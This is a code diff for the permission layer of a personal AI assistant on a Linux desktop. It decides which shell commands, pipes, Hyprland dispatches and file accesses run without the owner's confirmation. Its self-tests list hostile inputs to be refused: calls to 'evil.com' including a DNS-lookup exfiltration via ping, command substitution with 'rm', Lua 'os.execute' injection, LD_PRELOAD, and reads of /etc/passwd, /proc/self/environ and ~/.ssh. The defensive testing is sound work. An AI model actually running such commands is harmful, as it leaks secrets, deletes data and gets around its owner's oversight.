@@ -12,7 +12,7 @@ A read has three answers now (verdict()), and Ahaan is asked for only one:
   secret    keys, vaults, .env, password stores, browser profiles, anything
             encrypted. Never, no card, no yes that could be the wrong one.
   private   it is named, filed or worded like somebody's papers (a passport,
-            a bank statement, a payslip): a card, starting on No.
+            a bank statement, a payslip): a card.
   ok        everything else. No card: "If i tell her to read a pdf or do
             something, no need to permission ask unless she is unsure of the
             file". Personal details in it are swapped for tags either way.
@@ -21,19 +21,21 @@ Before this every file outside ~/EVE had a card, and a card for a lecture PDF
 is how a yes stops being read.
 
 Writes: ~/EVE is free. Anywhere else, any file that is not secret, shown as a
-diff on a card that starts on No. That includes ~/.config and the usual shell
+diff on a card. That includes ~/.config and the usual shell
 dotfiles ("make it that it can edit files i allow it to"); until this date
 hidden files and scripts were refused outright. Two things stay refused even
 with a yes: EVE's own rules, and his list of things to hide.
 """
 import os
 import re
+import shlex
 import stat
 import subprocess
 import sys
 from pathlib import Path
 
 import privacy
+import sandbox
 
 HOME = Path.home()
 PROJECTS = HOME / "projects"
@@ -190,7 +192,9 @@ def encrypted(p):
 
 
 def expand(path):
-    return Path(os.path.expanduser(str(path).strip()))
+    """A path as a model or Ahaan wrote it. Every file tool comes through
+    here before any rule is applied, so /home/eve/.ssh is judged as ~/.ssh."""
+    return Path(os.path.expanduser(sandbox.outside(str(path).strip())))
 
 
 def read_ok(path):
@@ -360,34 +364,106 @@ def _no_write_flags(bad):
 
 
 def _plain(args):
-    # a word, a path, a number, a flag: no glob, no ~ expansion surprises
-    return all(re.fullmatch(r"[\w@%+=:,./~-]{1,200}", a) for a in args)
+    # One argument each, handed over as it is or quoted again by free(), so a
+    # space, a | or a * in one is only a character: `pacman -Ss "a|b"` and a
+    # folder with a space in its name were cards until 2026-12-24.
+    return all(re.fullmatch(r"[^\x00-\x1f\x7f$`]{1,200}", a) for a in args)
+
+
+# These four check what IS allowed. They used to list what was not, and these
+# got past it, read as harmless (found 2026-12-24, going over the list before
+# widening it; none is in her log): `tree -ao FILE` writes the file, `journalctl
+# --cursor-file=FILE` too, `systemctl --user revert X status` undoes a unit's
+# settings, `systemctl -H host status` connects out, `date -f FILE` prints it.
+def _tree(args):
+    i = 0
+    while i < len(args):
+        a = args[i]
+        if a in ("-L", "-I", "-P"):
+            i += 2
+            continue
+        if a.startswith("-") and a not in ("--du", "--dirsfirst", "--noreport", "--prune") and not re.fullmatch(r"-[adfhsiDCrtFpugQ]+", a):
+            return False
+        i += 1
+    return _ls(args)
+
+
+def _date(args):
+    i = 0
+    while i < len(args):
+        if args[i] in ("-d", "--date"):
+            i += 1
+        elif not re.fullmatch(r"\+.*|--date=.*|-u|--utc|-R|-I\w*", args[i]):
+            return False
+        i += 1
+    return _plain(args)
+
+
+def _systemctl(args):
+    i, verb = 0, ""
+    while i < len(args):
+        a = args[i]
+        if a in ("-t", "-p", "-n", "-P"):
+            i += 1
+        elif a.startswith("-"):
+            if not re.fullmatch(r"--(user|system|no-pager|full|all|failed|plain|no-legend|quiet|reverse)|-[larq]+|--(type|state|property|lines)=.*", a):
+                return False
+        elif not verb:
+            verb = a
+        i += 1
+    return _plain(args) and (verb in ("status", "list-units", "list-timers", "list-sockets", "is-active", "is-enabled", "is-failed", "show",
+                                      "list-unit-files", "list-dependencies", "get-default") or (not verb and "--failed" in args))
 
 
 def _journal(args):
-    bad = {"--vacuum-size", "--vacuum-time", "--vacuum-files", "--rotate", "--flush", "--sync",
-           "--relinquish-var", "--smart-relinquish-var", "--setup-keys", "--update-catalog", "-o", "--output-fields"}
-    if any(a.split("=")[0] in bad for a in args):
-        return False
-    # bounded: -n N up to 300, and -f would never return
-    if "-f" in args or "--follow" in args:
-        return False
     for i, a in enumerate(args):
-        if a in ("-n", "--lines") and (i + 1 >= len(args) or not args[i + 1].isdigit() or int(args[i + 1]) > 300):
+        if a in ("-n", "--lines"):
+            # bounded: up to 300. -f would never return, and is not below.
+            if i + 1 >= len(args) or not args[i + 1].isdigit() or int(args[i + 1]) > 300:
+                return False
+        elif a.startswith("-") and not re.fullmatch(
+                r"-[bkxerqa]+|-\d{1,3}|-n[1-9]\d?|-[uptgSU]|--(user|system|no-pager|dmesg|reverse|catalog|quiet|all|utc|no-hostname|boot|unit|user-unit"
+                r"|priority|grep|identifier|since|until|disk-usage|list-boots)|--(boot|unit|user-unit|priority|grep|identifier|since|until)=.*", a):
             return False
     return _plain(args)
 
 
+# Moving windows and workspaces about is undone by moving them back, so it runs
+# without a card (2026-12-24, Ahaan: "Can we have hyprctl safe commands on no
+# ask?"). But `hyprctl dispatch` takes Lua, so "dispatch" says nothing about
+# what will run: hl.dsp.exec_cmd is one of them, and any other expression goes
+# too. So the whole of it has to be ONE call from this list, with nothing but
+# plain numbers, true/false and strings in it. Left out on purpose: exec_*,
+# exit, close, kill, signal (they end things), send_shortcut, send_key_state,
+# pass, global (they press keys in other apps), submap, event, set_prop (it can
+# show a window that is hidden from recordings), reload_config, change_id.
+_DSP = (r"focus|layout|no_op|workspace\.(?:toggle_special|move|swap_monitors)|group\.(?:toggle|next|prev|active|move_window)"
+        r"|window\.(?:move|resize|center|float|fullscreen|fullscreen_state|pin|pseudo|swap|cycle_next|bring_to_top|alter_zorder)")
+_LUA = r"""(?:-?\d+(?:\.\d+)?|true|false|"[^"\\\n]{0,120}"|'[^'\\\n]{0,120}')"""
+SAFE_DISPATCH = re.compile(rf"hl\.dsp\.(?:{_DSP})\( *(?:{_LUA}|\{{ *(?:\w+ *= *{_LUA} *(?:, *\w+ *= *{_LUA} *)*,? *)?\}})? *\)")
+
+
 def _hyprctl(args):
-    read = {"clients", "monitors", "workspaces", "activewindow", "activeworkspace", "version",
-            "devices", "layers", "binds", "cursorpos", "animations", "instances", "systeminfo", "-j"}
+    read = {"clients", "monitors", "workspaces", "activewindow", "activeworkspace", "version", "configerrors", "layouts", "globalshortcuts",
+            "workspacerules", "splash", "status", "devices", "layers", "binds", "cursorpos", "animations", "instances", "systeminfo", "-j"}
+    rest = [a for a in args if a != "-j"]
+    if len(rest) == 2 and rest[0] == "dispatch":
+        return bool(SAFE_DISPATCH.fullmatch(rest[1]))
+    if len(rest) == 2 and rest[0] in ("getoption", "decorations"):
+        return bool(re.fullmatch(r"[\w:.-]+", rest[1]))
     return bool(args) and all(a in read for a in args)
 
 
 def _pacman(args):
     if not args or not re.fullmatch(r"-(Q[a-z]*|Ss|Si|Sii|F[sly]?)", args[0]):
         return False
-    return _plain(args[1:]) and not any(a.startswith("-") and re.search(r"[yuSRU]", a) for a in args[1:])
+    return _plain(args[1:]) and not any(a.startswith("-") and (a.startswith("--") or re.search(r"[yuSRU]", a)) for a in args[1:])
+
+
+def _facts(args):
+    """cat, of what the kernel says about the machine and nothing else."""
+    return bool(args) and all(re.fullmatch(r"/sys/class/(power_supply|dmi|thermal|hwmon|backlight|leds)/[\w:./-]+"
+                                           r"|/proc/(cpuinfo|meminfo|loadavg|uptime|version)|/etc/os-release", a) and ".." not in a for a in args)
 
 
 def _playerctl(args):
@@ -412,7 +488,8 @@ def _playerctl(args):
 
 
 def _ls(args):
-    return _plain(args) and not any(_in_secret_place(expand(a).absolute()) for a in args if not a.startswith("-"))
+    # Outside commands run in home, so that is what a bare name is under.
+    return _plain(args) and not any(_in_secret_place(HOME / expand(a)) for a in args if not a.startswith("-"))
 
 
 ALLOW = {
@@ -420,7 +497,7 @@ ALLOW = {
     "uname": _flags_only({"-a", "-r", "-m", "-n", "-s", "-v", "-o"}),
     "whoami": _flags_only(set()),
     "hostname": _flags_only(set()),
-    "date": lambda a: _plain(a) and not any(x in ("-s", "--set") or x.startswith("--set") for x in a),
+    "date": _date,
     "cal": _plain,
     "df": lambda a: _plain(a),
     "free": _flags_only({"-h", "-m", "-g", "-w", "--si"}),
@@ -443,8 +520,7 @@ ALLOW = {
     "wpctl": _subcmd({"status", "inspect", "get-volume"}, _plain),
     "playerctl": _playerctl,
     "bluetoothctl": _subcmd({"show", "devices", "info", "list"}, _plain),
-    "systemctl": lambda a: _plain(a) and any(x in ("status", "list-units", "list-timers", "is-active", "is-enabled", "is-failed", "show", "list-unit-files", "--failed") for x in a)
-                           and not any(x in ("start", "stop", "restart", "reload", "enable", "disable", "mask", "unmask", "kill", "edit", "set-property", "daemon-reload", "isolate", "reboot", "poweroff", "suspend", "hibernate") for x in a),
+    "systemctl": _systemctl,
     "journalctl": _journal,
     "hyprctl": _hyprctl,
     "pacman": _pacman,
@@ -453,10 +529,12 @@ ALLOW = {
     "ls": _ls,
     "du": lambda a: _ls(a) and all(x in ("-h", "-s", "-sh", "-hs", "-d1", "--max-depth=1", "-c") or not x.startswith("-") for x in a),
     "stat": _ls,
-    "tree": lambda a: _ls(a) and "-o" not in a,
-    "fastfetch": _flags_only(set()),
+    "tree": _tree,
+    "cat": _facts,
+    "asusctl": lambda a: a == ["battery", "info"],
+    "fastfetch": _flags_only({"--logo", "none", "--pipe"}),
     "powerprofilesctl": _subcmd({"get", "list"}),
-    "timedatectl": lambda a: a in ([], ["status"]),
+    "timedatectl": lambda a: a in ([], ["status"], ["show"]),
     "loginctl": lambda a: a in ([], ["list-sessions"], ["session-status"]),
     "fc-list": _plain,
     "acpi": _flags_only({"-b", "-V", "-i"}),
@@ -486,6 +564,145 @@ def run_ok(argv):
     return argv, None
 
 
+# ── several of them, joined ─────────────────────────────────────────────
+# `hyprctl clients | grep brave` reads as little as `hyprctl clients`, and was
+# a card (2026-12-24, Ahaan: "good security but not for stupid shit"). The line
+# is taken apart here, every part is checked, and what runs is put together
+# again from the checked words, each one quoted. So bash is never shown
+# anything this did not understand: a $, a `, a glob, a bracket or a redirect
+# into a file makes the whole line a card.
+def _words(cmd):
+    """-> [[word, …], "|", [word, …], …] or None."""
+    out, words, cur, i, n = [], [], None, 0, len(cmd)
+    while i < n:
+        c = cmd[i]
+        r = re.compile(r"(?:2>|&>|>|1>)[ ]?/dev/null(?![^\s|;&])|2>&1(?![^\s|;&])").match(cmd, i) if cur is None else None
+        if r:
+            i = r.end()
+            continue
+        if c in " \t":
+            if cur is not None:
+                words.append(cur)
+                cur = None
+        elif c in "|;&\n":
+            if cur is not None:
+                words.append(cur)
+                cur = None
+            op = cmd[i:i + 2] if cmd[i:i + 2] in ("||", "&&") else c
+            if op == "&":
+                return None
+            if op == "\n":
+                op = ";"
+            if words:
+                out += [words, op]
+                words = []
+            elif op != ";":
+                return None
+            i += len(op)
+            continue
+        elif c == "'":
+            j = cmd.find("'", i + 1)
+            if j < 0:
+                return None
+            cur = (cur or "") + cmd[i + 1:j]
+            i = j
+        elif c == '"':
+            cur, i = cur or "", i + 1
+            while i < n and cmd[i] != '"':
+                if cmd[i] == "`" or (cmd[i] == "$" and re.match(r"[\w({@*#?$!-]", cmd[i + 1:i + 2])):
+                    return None
+                if cmd[i] == "\\" and cmd[i + 1:i + 2] in ("$", "`", '"', "\\"):
+                    i += 1
+                cur += cmd[i]
+                i += 1
+            if i >= n:
+                return None
+        elif c == "\\":
+            if i + 1 >= n or cmd[i + 1] == "\n":
+                return None
+            cur = (cur or "") + cmd[i + 1]
+            i += 1
+        elif c in "$`*?(){}<>[]!#":
+            return None
+        elif c == "~" and cur is None:
+            if cmd[i + 1:i + 2] not in ("/", "", " "):
+                return None
+            cur = str(HOME)
+        else:
+            cur = (cur or "") + c
+        i += 1
+    if cur is not None:
+        words.append(cur)
+    if words:
+        out.append(words)
+    elif out and out[-1] == ";":
+        out.pop()
+    return out if out and isinstance(out[-1], list) else None
+
+
+def _opts(flags="", values="", most=0):
+    """Checks a filter's arguments. flags: letters that stand alone; values:
+    letters that take one; most: how many plain words may follow. A filter
+    given a file name would read that file, so none is allowed one."""
+    def check(args):
+        plain, i = 0, 0
+        while i < len(args):
+            a = args[i]
+            m = re.fullmatch(rf"-([{flags or '~'}]*)([{values or '~'}])?(.*)", a, re.S) if a.startswith("-") and len(a) > 1 else None
+            if a.startswith("-") and len(a) > 1:
+                if not m or (m[3] and not m[2]):
+                    return False
+                if m[2] and not m[3]:
+                    i += 1
+                    if i >= len(args):
+                        return False
+            else:
+                plain += 1
+            i += 1
+        return plain <= most
+    return check
+
+
+def _grep(args):
+    return _opts("EFPGivnwxcoqshH", "ABCm", 1)(args) and any(not a.startswith("-") for a in args)
+
+
+def _jq(args):
+    # One filter, and none of the words that reach outside its input.
+    return _opts("rcsMjSae", "", 1)(args) and not any(re.search(r"\b(import|include|env|input_filename|modulemeta)\b|\$ENV|\$__", a) for a in args)
+
+
+FILTERS = {
+    "grep": _grep, "jq": _jq, "wc": _opts("lwcmL"), "sort": _opts("nrufhbVgsd", "kt"), "uniq": _opts("cdui", "fsw"),
+    "head": lambda a: _opts("qv", "nc")(a) or bool(len(a) == 1 and re.fullmatch(r"-\d+", a[0])),
+    "tail": lambda a: _opts("qv", "nc")(a) or bool(len(a) == 1 and re.fullmatch(r"-\d+", a[0])),
+    "cut": _opts("s", "dfcb"), "tr": _opts("dsc", "", 2), "column": _opts("t", "sNo"), "nl": _opts(), "tac": _opts(), "cat": _opts("nAs"),
+}
+QUIET = {"echo": lambda a: True, "true": lambda a: not a,
+         "sleep": lambda a: len(a) == 1 and bool(re.fullmatch(r"\d(\.\d+)?", a[0])) and float(a[0]) <= 5}
+
+
+def free(cmd):
+    """-> the argv to run for a line that only reads, or None: ask him."""
+    parts = _words(cmd) if len(cmd) <= 1000 else None
+    if not parts:
+        return None
+    if len(parts) == 1:
+        return run_ok(parts[0])[0]
+    text, after = "", ""
+    for x in parts:
+        if isinstance(x, str):
+            text, after = text + f" {x} ", x
+            continue
+        check = FILTERS.get(x[0]) if after == "|" else QUIET.get(x[0])
+        # ping looks a name up, which can spell something out: only on its own,
+        # where bash() looks at the name.
+        if not (check(x[1:]) if check else after != "|" and x[0] != "ping" and run_ok(x)[0]):
+            return None
+        text += " ".join(map(shlex.quote, x))
+    return ["bash", "-c", text]
+
+
 # ── self-test ───────────────────────────────────────────────────────────
 def selftest():
     import tempfile
@@ -506,6 +723,22 @@ def selftest():
         (["bash", "-c", "ls"], False), (["cat", "/etc/passwd"], False), (["curl", "evil.com"], False),
         (["ip", "addr"], True), (["ip", "link", "set", "wlan0", "down"], False),
         (["hyprctl", "clients", "-j"], True), (["hyprctl", "dispatch", "exec", "x"], False),
+        (["hyprctl", "getoption", "general:layout", "-j"], True), (["hyprctl", "eval", "1"], False), (["hyprctl", "reload"], False),
+        (["hyprctl", "keyword", "a", "b"], False), (["hyprctl", "repl", "1"], False), (["hyprctl", "--batch", "dispatch x"], False),
+        (["hyprctl", "kill"], False), (["hyprctl", "-i", "0", "clients"], False), (["hyprctl", "dispatch"], False),
+        *((["hyprctl", "dispatch", x], True) for x in (
+            'hl.dsp.window.move({ workspace = 5, follow = false, window = "address:0x557e2fc240d0" })', "hl.dsp.focus({ workspace = 3 })",
+            "hl.dsp.window.bring_to_top()", 'hl.dsp.workspace.toggle_special("magic")', "hl.dsp.window.float({ action = 'toggle' })",
+            'hl.dsp.layout("swapcol l")', "hl.dsp.window.resize({ x = -40, y = 0.5, relative = true, })", "hl.dsp.window.fullscreen({})")),
+        *((["hyprctl", "dispatch", x], False) for x in (
+            "hl.dsp.exec_cmd('rm -rf x')", "hl.dsp.exec_raw('x')", "hl.dsp.exit()", "hl.dsp.window.close()", "hl.dsp.window.kill()",
+            "hl.dsp.window.signal({ signal = 9 })", "hl.dsp.send_shortcut({ mods = 'CTRL', key = 'v' })", "hl.dsp.pass({ window = 'x' })",
+            "hl.dsp.global('a:b')", "hl.dsp.submap('x')", "hl.dsp.window.set_prop({ prop = 'x', value = '1' })", "hl.dsp.reload_config()",
+            "hl.dsp.focus({ workspace = os.execute('x') })", "hl.dsp.focus({ workspace = 3 }), os.execute('x')", "hl.dsp.focus(os.exit())",
+            "hl.dsp.focus({ workspace = 3 }) or os.execute('x')", "hl.dsp.focus({ workspace = 'a' .. os.getenv('HOME') })",
+            "hl.dsp.focus({ workspace = 3 });os.execute('x')", "(function() os.execute('x') end)()", "hl.dsp.focus{ workspace = 3 }",
+            'hl.dsp.focus({ workspace = "a\\" .. os.execute(1) .. \\"" })', "hl.dsp.focus({ workspace = [[x]] })", "hl.dsp.focus({ ['a'] = 1 })",
+            "hl.dsp.focus({ workspace = 'a'..b })", "hl.dsp.focus({ function() end })", "hl.dsp['exec_cmd']('x')", "hl.dsp.focus({}) -- x")),
         (["pacman", "-Qi", "kitty"], True), (["pacman", "-S", "x"], False), (["pacman", "-Syu"], False),
         (["pacman", "-Qs", "-y"], False),
         (["systemctl", "--user", "status", "hypridle"], True), (["systemctl", "stop", "sshd"], False),
@@ -515,6 +748,21 @@ def selftest():
         (["date"], True), (["date", "-s", "2020-01-01"], False),
         (["bluetoothctl", "devices"], True), (["bluetoothctl", "remove", "AA"], False),
         (["find", "/", "-delete"], False), (["ls", "$(rm x)"], False),
+        (["pacman", "-Ss", "a|b"], True), (["pacman", "-Q", "--config", "/x"], False), (["pacman", "-Qs", "--sync"], False),
+        (["pgrep", "-af", "a|b"], True), (["date", "-d", 'TZ="America/New_York" now', "+%A, %d %B"], True), (["date", "-f", "/x"], False),
+        (["date", "--fil=/x"], False), (["date", "-uf", "/x"], False), (["date", "--se=1"], False), (["date", "12242026"], False),
+        (["tree", "-L", "3", "~/Pictures/a folder"], True), (["tree", "-ao", "x"], False), (["tree", "-R", "-L", "1"], False),
+        (["tree", "--fromfile", "x"], False), (["tree", "--output=x"], False), (["tree", "~/.ssh"], False),
+        (["journalctl", "-b", "-p", "err", "--since", "1 hour ago"], True), (["journalctl", "-k", "-b", "-g", "DMI:", "-n", "5", "--no-pager"], True),
+        (["journalctl", "--cursor-file=x"], False), (["journalctl", "--cursor-f=x"], False), (["journalctl", "--rotat"], False),
+        (["journalctl", "-n9999"], False), (["journalctl", "-xef"], False), (["journalctl", "--fo"], False),
+        (["systemctl", "--user", "revert", "x", "status"], False), (["systemctl", "-H", "evil.com", "status"], False),
+        (["systemctl", "--user", "set-environment", "A=1", "show"], False), (["systemctl", "--host=evil.com", "status"], False),
+        (["systemctl", "--failed"], True), (["systemctl", "list-units", "-t", "service"], True), (["systemctl", "is-active", "asusd"], True),
+        (["cat", "/sys/class/power_supply/BAT0/capacity"], True), (["cat", "/sys/class/dmi/id/../../../../etc/passwd"], False),
+        (["cat", "-A", "/proc/meminfo"], False), (["cat", "/proc/self/environ"], False), (["timedatectl", "show"], True),
+        (["timedatectl", "set-time", "1"], False), (["asusctl", "battery", "info"], True), (["asusctl", "battery", "limit", "80"], False),
+        (["fastfetch", "--logo", "none"], True), (["fastfetch", "--config", "x"], False), (["fastfetch", "--logo", "/x"], False),
     ]:
         expect("run " + " ".join(argv), run_ok(argv)[0] is not None, want)
 
@@ -568,6 +816,26 @@ def selftest():
         (d / "passport.txt").write_text("x")
         expect("verdict private", verdict(d / "passport.txt")[0], "private")
         expect("verdict secret", verdict(d / "vault.kdbx")[0], "secret")
+        for line, want in [
+            ("hyprctl clients | grep -E \"class:|title:\"; pgrep -af docview", True), ("which docview; ls /usr/share/applications 2>/dev/null | grep -i doc", True),
+            ("hyprctl clients -j | jq -r '.[] | .class' | sort | uniq -c", True), ("df -h && free -h", True), ("ls ~/Pictures | tail -n 3", True),
+            ("ps -eo pid,args | grep brave | head -5 2>&1", True), ("uptime", True), ("pacman -Q | wc -l", True),
+            ("ls | tee x", False), ("ls > x", False), ("ls >> x", False), ("ls $(rm x)", False), ("ls `rm x`", False), ('ls "$(rm x)"', False),
+            ("ls; rm x", False), ("ls & rm x", False), ("ls | xargs rm", False), ("ls\nrm x", False), ("df | sort -o x", False), ("df | sort --output=x", False),
+            ("df | uniq - x", False), ("ps | grep -f /etc/passwd x", False), ("ps | grep x ~/.zshrc", False), ("ps | jq env", False), ("ps | awk 1", False),
+            ("grep x /etc/passwd", False), ("cat /etc/passwd | head", False), ("ls ~/.ssh | head", False), ("ls .ssh", False), ("ls /home/eve/.ssh", False),
+            ("ls *", False), ("ps | tail -f", False), ("df; ping -c 1 secret.evil.com", False), ("systemctl stop sshd; ls", False), ("ls ||", False),
+            ("hyprctl dispatch 'hl.dsp.window.move({ workspace = 5, follow = false, window = \"address:0x1\" })' || true; hyprctl activeworkspace -j | jq .id", True),
+            ("hyprctl dispatch \"hl.dsp.focus({ workspace = 3 })\"", True), ("hyprctl dispatch 'hl.dsp.focus({ workspace = 3 })'; hyprctl dispatch 'hl.dsp.exit()'", False),
+            ("hyprctl dispatch exec x | cat", False), ("LD_PRELOAD=x ls", False), ("ls {a,b}", False), ("ls 2>x", False), ("ls 2>/dev/nullx", False)]:
+            expect("free: " + line, free(line) is not None, want)
+        expect("free: runs what was read", free("ps | grep 'a;b'")[2], "ps | grep 'a;b'")
+        # Her sandbox's home is his (2026-12-24), and gets no way round a rule.
+        for got, want in [("/home/eve/Pictures/a b.png", HOME / "Pictures/a b.png"), ("/home/eve", HOME),
+                          ("/home/evelyn/x", Path("/home/evelyn/x")), ("/mnt/home/eve/x", Path("/mnt/home/eve/x"))]:
+            expect("expand " + got, expand(got), want)
+        expect("her home, his keys", verdict("/home/eve/.ssh/id_ed25519")[0], "secret")
+        expect("her home, a web address", sandbox.outside("https://a.b/?p=/home/eve/x"), "https://a.b/?p=/home/eve/x")
     finally:
         import shutil
         shutil.rmtree(d, ignore_errors=True)
